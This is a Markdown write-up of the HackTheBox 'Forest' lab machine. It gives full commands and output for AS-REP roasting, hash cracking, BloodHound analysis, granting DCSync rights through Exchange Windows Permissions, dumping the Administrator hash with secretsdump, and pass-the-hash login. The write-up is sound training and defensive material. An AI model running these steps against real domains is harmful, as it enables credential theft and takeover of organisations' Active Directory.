@@ -1,0 +1,239 @@
+---
+title: "Forest"
+description: "HackTheBox Forest: anonymous LDAP enumeration finds svc-alfresco without pre-authentication, AS-REP roasting cracks to WinRM, and Account Operators abuse through Exchange Windows Permissions grants DCSync for pass-the-hash root."
+date: "2026-12-29"
+difficulty: "Easy"
+published: true
+---
+
+# Forest
+
+[Machine link](https://app.hackthebox.com/machines/Forest)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Forest |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Windows (Server 2016) |
+| **Release** | 2019-10-12, retired 2020-03-21 |
+| **Target** | 10.129.95.210 |
+| **Domain** | htb.local |
+| **Attack vector** | Anonymous RPC/LDAP enumeration, AS-REP roasting, BloodHound, Account Operators to Exchange Windows Permissions, DCSync, pass-the-hash |
+
+## Summary
+
+Forest is an easy Windows machine featuring a Domain Controller in a domain with Exchange Server installed. Anonymous RPC and LDAP binds allow enumeration of domain users and groups, exposing a service account (`svc-alfresco`) with Kerberos pre-authentication disabled. Cracking its AS-REP roasting hash grants WinRM access. Because `svc-alfresco` belongs to `Account Operators`, it can create a domain account and add it to `Exchange Windows Permissions`, which holds `WriteDACL` over the domain, enabling DCSync rights via PowerView, dumping the `Administrator` NTLM hash with `secretsdump.py`, and authenticating via pass-the-hash.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.95.210
+```
+
+```text
+PORT     STATE SERVICE      VERSION
+53/tcp   open  domain       Simple DNS Plus
+88/tcp   open  kerberos-sec Microsoft Windows Kerberos
+135/tcp  open  msrpc        Microsoft Windows RPC
+139/tcp  open  netbios-ssn  Microsoft Windows netbios-ssn
+389/tcp  open  ldap         Microsoft Windows Active Directory LDAP (Domain: htb.local)
+445/tcp  open  microsoft-ds Windows Server 2016 Standard microsoft-ds (workgroup: HTB)
+5985/tcp open  http         Microsoft HTTPAPI httpd 2.0 (WinRM)
+Service Info: Host: FOREST; OS: Windows
+```
+
+### Task 1
+
+**For which domain is this machine a Domain Controller?**
+
+```bash
+echo "10.129.95.210 htb.local" | sudo tee -a /etc/hosts
+```
+
+**Answer:** `htb.local`
+
+### Task 2
+
+**Which of the following services allows for anonymous authentication and can provide us with valuable information about the machine? FTP, LDAP, SMB, WinRM**
+
+**Answer:** `LDAP`
+
+### Task 3
+
+**Which user has Kerberos Pre-Authentication disabled?**
+
+Anonymous RPC binds enumerate the domain. `enumdomusers` returns, among others, `Administrator`, `sebastien`, `lucinda`, `svc-alfresco`, `andy`, `mark` and `santi`, while `enumdomgroups` includes `Exchange Windows Permissions`:
+
+```console
+$ rpcclient -U "" -N 10.129.95.210
+rpcclient $> enumdomusers
+user:[Administrator] rid:[0x1f4]
+user:[sebastien] rid:[0x479]
+user:[lucinda] rid:[0x47a]
+user:[svc-alfresco] rid:[0x47b]
+user:[andy] rid:[0x47e]
+user:[mark] rid:[0x47f]
+user:[santi] rid:[0x480]
+rpcclient $> enumdomgroups
+group:[Domain Admins] rid:[0x200]
+group:[Exchange Windows Permissions] rid:[0x461]
+group:[Service Accounts] rid:[0x47c]
+group:[Privileged IT Accounts] rid:[0x47d]
+```
+
+Validate candidates with kerbrute:
+
+```bash
+/opt/kerbrute_linux_amd64 userenum --dc 10.129.95.210 -d htb.local users.txt
+```
+
+```text
+[+] VALID USERNAME:       Administrator@htb.local
+[+] VALID USERNAME:       lucinda@htb.local
+[+] VALID USERNAME:       andy@htb.local
+[+] VALID USERNAME:       svc-alfresco@htb.local
+[+] VALID USERNAME:       santi@htb.local
+[+] VALID USERNAME:       mark@htb.local
+Done! Tested 9 usernames (6 valid) in 0.165 seconds
+```
+
+Test each valid user with `GetNPUsers.py`. Only one has `UF_DONT_REQUIRE_PREAUTH` set and returns a hash:
+
+```bash
+for user in $(cat users.txt); do GetNPUsers.py -no-pass -dc-ip 10.129.95.210 htb/${user} | grep -v Impacket; done
+```
+
+```text
+[*] Getting TGT for svc-alfresco
+$krb5asrep$23$svc-alfresco@HTB:c40313dd...[truncated]
+```
+
+**Answer:** `svc-alfresco`
+
+### Task 4
+
+**What is the password of the user svc-alfresco?**
+
+The example hashes show mode `18200` for Kerberos 5 AS-REP. Crack the saved hash:
+
+```bash
+hashcat -m 18200 -a 0 svc-alfresco.hash /usr/share/wordlists/rockyou.txt
+```
+
+```text
+$krb5asrep$23$svc-alfresco@HTB:c40313dd...:s3rv…vice
+```
+
+**Answer:** `s3rv…vice`
+
+### Task 5
+
+**To what port can we connect with these creds to get an interactive shell?**
+
+```bash
+evil-winrm -i 10.129.95.210 -u svc-alfresco -p 's3rv…vice'
+```
+
+**Answer:** `5985`
+
+### Task 6: User Flag
+
+```console
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> type user.txt
+7a99…e28a
+```
+
+## Privilege Escalation
+
+### Task 7
+
+**Which group has WriteDACL permissions over the HTB.LOCAL domain? Give the group name without the @htb.local.**
+
+Upload SharpHound, run it, download the zip and load it into BloodHound started with `bloodhound-start` (UI at `http://127.0.0.1:8080`, default `admin` / `admin`):
+
+![Uploading the BloodHound zip in the local BloodHound instance](/images/writeups/hackthebox/forest-bloodhound-upload.png)
+
+BloodHound shows the domain object is writable by `Exchange Windows Permissions`.
+
+**Answer:** `Exchange Windows Permissions`
+
+### Task 8
+
+**The user svc-alfresco is a member of a group that allows them to add themself to the "Exchange Windows Permissions" group. Which group is that?**
+
+The service account node confirms `Do Not Require Pre-Authentication: TRUE`:
+
+![BloodHound node for SVC-ALFRESCO@HTB.LOCAL](/images/writeups/hackthebox/forest-svc-alfresco.png)
+
+Its MemberOf edges include `ACCOUNT OPERATORS@HTB.LOCAL`, reachable through Privileged IT Accounts:
+
+![svc-alfresco MemberOf graph including Account Operators](/images/writeups/hackthebox/forest-memberof.png)
+
+The Account Operators group description confirms its ability to administer domain user and group accounts:
+
+![BloodHound node for ACCOUNT OPERATORS@HTB.LOCAL](/images/writeups/hackthebox/forest-account-operators.png)
+
+**Answer:** `Account Operators`
+
+### Task 9
+
+**Which of the following attacks you can perform to elevate your privileges with a user that has WriteDACL on the domain? PassTheHash, PassTheTicket, DCSync, KrbRelay**
+
+**Answer:** `DCSync`
+
+### Root Flag
+
+Using Account Operators privileges, create a domain user, add it to `Exchange Windows Permissions`, grant DCSync rights with PowerView, dump the Administrator NTLM hash, and authenticate via WinRM pass-the-hash:
+
+```console
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> net user tues 'Pass…0rd!' /add /domain
+The command completed successfully.
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> net group "Exchange Windows Permissions" tues /add /domain
+The command completed successfully.
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> Import-Module C:/Users/svc-alfresco/Desktop/powerview.ps1
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> $Sec = ConvertTo-SecureString 'Pass…0rd!' -AsPlainText -Force
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> $Cred = New-Object System.Management.Automation.PSCredential('htb.local\tues',$Sec)
+*Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> Add-ObjectAcl -PrincipalIdentity tues -Rights DCSync -Credential $Cred
+```
+
+```bash
+secretsdump.py 'tues:Pass…0rd!@10.129.95.210' -just-dc-user Administrator -just-dc-ntlm
+```
+
+```text
+htb.local\Administrator:500:aad3b435b51404eeaad3b435b51404ee:3269…eea6:::
+```
+
+```bash
+evil-winrm -i 10.129.95.210 -u Administrator -H 3269…eea6
+```
+
+```console
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> type root.txt
+275f…b178
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Forest](/images/writeups/hackthebox/forest-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Anonymous directory binds are information disclosure.** `rpcclient` listed every user and group without credentials.
+- **Pre-authentication disabled means offline cracking.** `svc-alfresco` returned an AS-REP hash to anyone, and rockyou recovered the password with hashcat mode `18200`.
+- **Group memberships are attack paths.** BloodHound showed `svc-alfresco` reaching `Account Operators`, which can create users and add them to privileged groups.
+- **WriteDACL on the domain enables DCSync.** Adding `Exchange Windows Permissions` membership and granting `Add-ObjectAcl -Rights DCSync` with PowerView gave replication rights.
+- **Dumped hashes authenticate directly.** The Administrator NT hash from `secretsdump.py` worked as a pass-the-hash credential in Evil-WinRM.
